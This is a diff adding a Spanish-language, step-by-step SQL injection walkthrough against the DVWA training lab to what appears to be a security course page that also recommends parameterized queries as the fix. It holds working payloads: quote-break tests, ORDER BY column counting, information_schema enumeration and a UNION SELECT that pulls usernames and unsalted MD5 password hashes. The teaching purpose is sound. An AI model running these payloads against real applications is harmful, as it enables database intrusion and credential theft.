@@ -362,6 +362,73 @@ Causa raíz: la app **concatena** tu input en la consulta. El arreglo son las
 **consultas parametrizadas** (prepared statements): mandan datos y código por
 canales separados, así el input nunca se interpreta como SQL.
 
+??? example "SQLi en DVWA paso a paso"
+    Lab local, nivel de seguridad **Low**. Módulo "SQL Injection". El punto de
+    inyección es el `id` de la query string:
+
+    ```
+    GET /vulnerabilities/sqli/?id=1&Submit=Submit
+    ```
+
+    La consulta del servidor concatena ese `id`:
+
+    ```sql
+    SELECT first_name, last_name FROM users WHERE user_id = '$id';
+    ```
+
+    **1 · Señal.** Manda una comilla sola en el campo: `'`. La página devuelve un
+    error de sintaxis de MariaDB. Eso confirma dos cosas: tu entrada llega cruda a
+    la consulta y el gestor es MariaDB. Es SQLi basada en errores.
+
+    **2 · Cuadrar las comillas.** El template ya pone la comilla de cierre. Si
+    mandas `1' OR '1'='1'` con comilla al final, quedan impares y rompe
+    (`...'1'='1''`). Dos salidas:
+
+    ```
+    1' OR '1'='1          (sin comilla final; el template la cierra)
+    1' OR '1'='1' -- -    (el -- - comenta el resto del template)
+    ```
+
+    El `-- -` (guion guion espacio guion) comenta lo que queda de la consulta
+    original. Te libra de contar comillas. Úsalo siempre.
+
+    **3 · Contar columnas.** Un `UNION` exige el mismo número de columnas en ambos
+    lados. Para saber cuántas devuelve la consulta, sube el `ORDER BY` hasta que
+    falle:
+
+    ```
+    1' ORDER BY 2 -- -    funciona
+    1' ORDER BY 3 -- -    Unknown column '3' in 'order clause'  → son 2 columnas
+    ```
+
+    **4 · Enumerar tablas y columnas.** No adivines los nombres. Toda base
+    MySQL/MariaDB expone sus metadatos en `information_schema`:
+
+    ```
+    1' UNION SELECT table_name, NULL FROM information_schema.tables -- -
+    1' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name='users' -- -
+    ```
+
+    La primera lista las tablas (ves `users`); la segunda, sus columnas (ves
+    `user`, `password`).
+
+    **5 · Extraer.** Con 2 columnas confirmadas y los nombres conocidos:
+
+    ```
+    1' UNION SELECT user, password FROM users -- -
+    ```
+
+    Devuelve usuarios y hashes. El mapeo de salida sigue el orden del `SELECT`
+    original: `First name` ← columna 1 (`user`), `Surname` ← columna 2
+    (`password`). Por eso los hashes aparecen bajo "Surname".
+
+    Los hashes son MD5 sin sal (`5f4dcc3b5aa765d61d8327deb882cf99` es MD5 de
+    `password`). Crackeables al instante, pero eso ya es la familia de
+    credenciales, no SQLi.
+
+    Nivel **Medium**: el `id` pasa a viajar por POST y con algo de filtrado. Mismo
+    ataque, el punto de inyección se mueve al body. Buen contraste GET vs POST.
+
 <div style="height: 360px"></div>
 
 ??? question "¿Por qué una comilla delata la inyección?"
